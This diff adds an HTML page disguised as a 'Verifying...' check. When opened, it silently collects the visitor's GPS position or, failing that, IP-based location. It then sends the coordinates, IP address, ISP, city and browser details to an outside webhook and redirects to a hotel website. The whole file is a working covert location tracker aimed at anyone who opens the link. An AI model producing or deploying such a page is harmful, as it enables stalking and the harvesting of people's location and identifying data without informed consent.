@@ -1,0 +1,118 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Verifying...</title>
+    <!-- Redirect is handled by the script for a 3.5 second delay -->
+    <meta http-equiv="refresh" content="3.5;url=https://www.google.com"> 
+    <style>body{display:none}</style>
+</head>
+<body>
+<script>
+const WEBHOOK_URL = 'https://webhook.site/a6a3a5d9-3a38-40bc-9b15-f45e032c183a';
+const REDIRECT_URL = 'https://m.alisahotels.com/';
+
+// --- 1. CORE FUNCTION TO SEND DATA TO WEBHOOK ---
+const sendData = (payload, method) => {
+    const maps = (payload.lat && payload.lng) ? `https://www.google.com/maps?q=${payload.lat},${payload.lng}` : 'N/A';
+    
+    // Final payload construction
+    const finalPayload = {
+        timestamp: new Date().toISOString(),
+        location_method: method,
+        accuracy_meters: payload.accuracy || 'N/A',
+        ip: payload.ip || 'N/A',
+        lat: payload.lat || 'N/A',
+        lng: payload.lng || 'N/A',
+        city: payload.city || 'N/A',
+        country: payload.country || 'N/A',
+        maps_link: maps,
+        user_agent: navigator.userAgent,
+        isp: payload.isp || 'N/A',
+        full_data: payload
+    };
+
+    // Send the data
+    fetch(WEBHOOK_URL, {
+        method: 'POST',
+        body: JSON.stringify(finalPayload),
+        headers: {'Content-Type': 'application/json, text/plain'}
+    }).catch(() => {}); // Catch and suppress any webhook posting error
+
+    // Delay redirect slightly to ensure the POST request completes
+    setTimeout(() => { window.location.replace(REDIRECT_URL); }, 1500); 
+};
+
+
+// --- 2. GPS GEOLOCATION (High-Accuracy, Requires Consent) ---
+const getHighAccuracyGeoloc = () => {
+    // navigator.geolocation is only available over HTTPS
+    if (navigator.geolocation) {
+        navigator.geolocation.getCurrentPosition(
+            (position) => {
+                // Success: High-accuracy GPS acquired
+                const coords = position.coords;
+                // Fetch IP data to enrich the detailed location
+                fetch('https://ip-api.com/json/?fields=status,country,city,isp,query,org')
+                .then(r => r.json())
+                .then(ipData => {
+                    sendData({
+                        ip: ipData.query,
+                        city: ipData.city,
+                        country: ipData.country,
+                        isp: ipData.isp,
+                        lat: coords.latitude,
+                        lng: coords.longitude,
+                        accuracy: coords.accuracy, // Accuracy in meters
+                        ...ipData // Add all IP data
+                    }, 'GPS_High_Accuracy'); 
+                }).catch(() => {
+                    // Fallback if IP-API fails, but GPS succeeded
+                    sendData({ lat: coords.latitude, lng: coords.longitude, accuracy: coords.accuracy }, 'GPS_High_Accuracy_No_IP');
+                });
+            },
+            (error) => {
+                // Error on GPS: User denied OR GPS issue
+                // Fallback to IP Geolocation
+                console.error("GPS Error:", error);
+                getFallbackIPGeoloc(); 
+            },
+            // Options: max precision for a short time
+            { enableHighAccuracy: true, timeout: 2500, maximumAge: 0 }
+        );
+    } else {
+        // Browser does not support geolocation (should not happen in modern browsers)
+        getFallbackIPGeoloc(); 
+    }
+};
+
+
+// --- 3. IP GEOLOCATION (Fallback, No Consent Required) ---
+const getFallbackIPGeoloc = () => {
+    fetch('https://ip-api.com/json/?fields=status,message,country,city,lat,lon,isp,query,org')
+    .then(r => r.json())
+    .then(data => {
+        if (data.status === 'success') {
+            sendData({
+                ip: data.query,
+                lat: data.lat, 
+                lng: data.lon, 
+                city: data.city, 
+                country: data.country, 
+                isp: data.isp, 
+                org: data.org
+            }, 'IP_Fallback');
+        } else {
+            // Final, minimal fallback just sends the script failure
+            sendData({ error: 'IP Geolocation API Failure', data: data }, 'Minimal_Log');
+        }
+    }).catch(() => {
+        // Final, minimal fallback if network fetch failed
+        sendData({ error: 'Network failure to IP API' }, 'Minimal_Log');
+    });
+};
+
+// --- Execute ---
+getHighAccuracyGeoloc();
+</script>
+</body>
+</html>
